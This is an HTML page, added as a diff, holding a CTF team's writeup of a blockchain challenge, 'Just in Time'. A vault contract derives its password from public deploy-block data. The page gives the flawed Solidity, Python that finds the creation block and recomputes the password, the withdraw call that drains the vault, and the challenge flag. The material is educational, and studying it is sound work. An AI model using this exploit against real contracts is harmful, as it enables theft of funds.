@@ -1,0 +1,246 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Just in Time · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A vault derives its password from the deploy block's timestamp, number and sender - all public - so it is recomputed exactly and the vault drains." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>just-in-time</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Just in Time <span class="page-sub">password from public chain data</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-blockchain">blockchain</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{t1m3_15_n0t_4_s3cr3t::jrLLK4JVipAx}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{t1m3_15_n0t_4_s3cr3t::jrLLK4JVipAx}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p><code>Chal</code> (&quot;our new vault&quot;) generates its password at deploy time from <strong>public chain data</strong> and
+only stores its hash. The password is
+<code>uint256(keccak256(abi.encodePacked(block.timestamp, block.number, msg.sender)))</code>, i.e. the
+deployment block&#39;s timestamp, the deployment block number, and <code>msg.sender</code> inside the
+<code>Chal</code> constructor — which is the <code>Setup</code> contract. All three inputs are readable from the
+chain, so the password can be recomputed exactly and <code>withdraw(password)</code> drains the vault.</p>
+<p>Win condition: <code>Setup.isSolved()</code> → <code>address(TARGET).balance == 0</code>, starting from a 100 ETH
+vault.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<p>Source: <code>contracts/Chal.sol</code>, <code>contracts/Setup.sol</code>, exploit <code>justintime_exploit.py</code>.</p>
+<h3 id="step-1-the-weak-password"><a class="wu-anchor" href="#step-1-the-weak-password" aria-hidden="true">#</a>Step 1 — the weak password</h3>
+<figure class="wu-code wu-code-output" data-lines="11">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-solidity">constructor() payable {
+    // A fresh password, generated at the exact moment the vault was created.
+    // Not even we know it!
+    uint256 password = uint256(keccak256(abi.encodePacked(block.timestamp, block.number, msg.sender)));
+    passwordHash = keccak256(abi.encodePacked(password));
+}
+
+function withdraw(uint256 password) external {
+    require(keccak256(abi.encodePacked(password)) == passwordHash, &quot;Wrong password&quot;);
+    payable(msg.sender).transfer(address(this).balance);
+}</code></pre>
+      
+    </figure><p><code>msg.sender</code> in the <code>Chal</code> constructor is <code>Setup</code> (Setup does <code>new Chal{value: 100 ether}()</code>),
+and <code>block.timestamp</code>/<code>block.number</code> are the ones of the block in which the challenge was
+deployed. Nothing here is secret.</p>
+<h3 id="step-2-locate-the-creation-block"><a class="wu-anchor" href="#step-2-locate-the-creation-block" aria-hidden="true">#</a>Step 2 — locate the creation block</h3>
+<p>The vault address is <code>Setup.TARGET()</code>. Its deploy block is found with a <button type="button" class="wu-gloss" data-def="A search that halves the remaining range each step, needing only log2(N) probes to pin down a value.">binary search</button> over
+<code>eth_getCode</code> (with a linear-scan fallback for pruned state):</p>
+<figure class="wu-code" data-lines="10">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">def</span> <span class="hljs-title function_">find_creation_block</span>(<span class="hljs-params">w3, address, latest=<span class="hljs-literal">None</span></span>):</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    latest = latest <span class="hljs-keyword">if</span> latest <span class="hljs-keyword">is</span> <span class="hljs-keyword">not</span> <span class="hljs-literal">None</span> <span class="hljs-keyword">else</span> w3.eth.block_number</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    lo, hi = <span class="hljs-number">0</span>, latest</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-keyword">while</span> lo &lt; hi:</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">        mid = (lo + hi) // <span class="hljs-number">2</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">        <span class="hljs-keyword">if</span> w3.eth.get_code(address, block_identifier=mid):</span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">            hi = mid</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc">        <span class="hljs-keyword">else</span>:</span></span>
+<span class="wu-line" data-line="9"><span class="wu-ln">9</span><span class="wu-lc">            lo = mid + <span class="hljs-number">1</span></span></span>
+<span class="wu-line" data-line="10"><span class="wu-ln">10</span><span class="wu-lc">    <span class="hljs-keyword">return</span> lo</span></span></code></pre>
+      
+    </figure><p>Also accepts <code>CREATION_BLOCK</code> from the environment to skip the search.</p>
+<h3 id="step-3-recompute-the-password"><a class="wu-anchor" href="#step-3-recompute-the-password" aria-hidden="true">#</a>Step 3 — recompute the password</h3>
+<figure class="wu-code" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">blk = w3.eth.get_block(blk_no)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">ts, num = blk[<span class="hljs-string">&quot;timestamp&quot;</span>], blk[<span class="hljs-string">&quot;number&quot;</span>]</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">seed = ts.to_bytes(<span class="hljs-number">32</span>, <span class="hljs-string">&quot;big&quot;</span>) + num.to_bytes(<span class="hljs-number">32</span>, <span class="hljs-string">&quot;big&quot;</span>) + <span class="hljs-built_in">bytes</span>.fromhex(setup_addr[<span class="hljs-number">2</span>:])</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">password = <span class="hljs-built_in">int</span>.from_bytes(keccak(seed), <span class="hljs-string">&quot;big&quot;</span>)</span></span></code></pre>
+      
+    </figure><p>Note the <code>abi.encodePacked</code> layout: each <code>uint256</code> is 32 big-endian bytes, the <code>address</code> is
+20 raw bytes (lowercased hex, no <code>0x</code>).</p>
+<h3 id="step-4-dry-run-then-withdraw"><a class="wu-anchor" href="#step-4-dry-run-then-withdraw" aria-hidden="true">#</a>Step 4 — dry-run, then withdraw</h3>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">chal.functions.withdraw(password).call({<span class="hljs-string">&quot;from&quot;</span>: acct.address})   <span class="hljs-comment"># must not revert</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">send(w3, acct, chal.functions.withdraw(password))</span></span></code></pre>
+      
+    </figure><p>The dry-run fails loudly if the reconstruction is wrong. On success the vault transfers its
+entire balance to the caller and <code>isSolved()</code> becomes true.</p>
+<h3 id="run"><a class="wu-anchor" href="#run" aria-hidden="true">#</a>Run</h3>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">RPC_URL=http://127.0.0.1:8545/&lt;uuid&gt; \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">PRIVATE_KEY=&lt;player key&gt; \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">SETUP_ADDRESS=&lt;setup addr&gt; \</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">FLAG=<span class="hljs-string">&#x27;PP{t1m3_15_n0t_4_s3cr3t::jrLLK4JVipAx}&#x27;</span> \</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">python3 justintime_exploit.py</span></span></code></pre>
+      
+    </figure><h3 id="expected-output"><a class="wu-anchor" href="#expected-output" aria-hidden="true">#</a>Expected output</h3>
+<p>No raw run log was retained; the block below is the literal format of the script&#39;s <code>print</code>
+statements (not a captured transcript).</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-text">[*] TARGET 0x... balance 100000000000000000000 wei
+[*] creation block N (timestamp T)
+[*] recovered password 0x...
+[+] password accepted by eth_call
+[+] withdraw() sent, TARGET balance now 0 wei
+[+] isSolved() = True
+FLAG: PP{t1m3_15_n0t_4_s3cr3t::jrLLK4JVipAx}</code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">PP{t1m3_15_n0t_4_s3cr3t::jrLLK4JVipAx}</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong><code>msg.sender</code> is Setup, not the player.</strong> It is tempting to hash the attacker address —
+the constructor&#39;s <code>msg.sender</code> is the <code>Setup</code> contract that did <code>new Chal(...)</code>, and the
+exploit correctly uses <code>setup_addr</code>.</li>
+<li><strong><code>abi.encodePacked</code>, not <code>abi.encode</code>.</strong> The inputs are packed (uint256|uint256|address,
+32+32+20 bytes), which is what makes the reconstruction a simple byte concatenation.
+Using <code>abi.encode</code> or a different address casing would produce the wrong hash.</li>
+<li><strong>The deploy block is not the latest block.</strong> The timestamp/number must come from the block
+where <code>TARGET</code> first got code — hence the binary search (or <code>CREATION_BLOCK=</code>). On a
+single-block dev chain the latest block happens to work, which is a common source of false
+confidence.</li>
+<li><strong>Dry-run first.</strong> <code>eth_call</code> on <code>withdraw(password)</code> costs nothing and is the cheapest
+<button type="button" class="wu-gloss" data-def="In an exploit, anything that answers a single yes/no question about hidden state, one query at a time.">oracle</button> that the password is right; it is done before spending gas.</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#step-1-the-weak-password">Step 1 — the weak password</a></li><li><a href="#step-2-locate-the-creation-block">Step 2 — locate the creation block</a></li><li><a href="#step-3-recompute-the-password">Step 3 — recompute the password</a></li><li><a href="#step-4-dry-run-then-withdraw">Step 4 — dry-run, then withdraw</a></li><li><a href="#run">Run</a></li><li><a href="#expected-output">Expected output</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="hold-your-horses.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Hold Your Horses</span></a>
+    <a class="wu-pager-link wu-pager-next" href="legacy-it.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Legacy IT</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
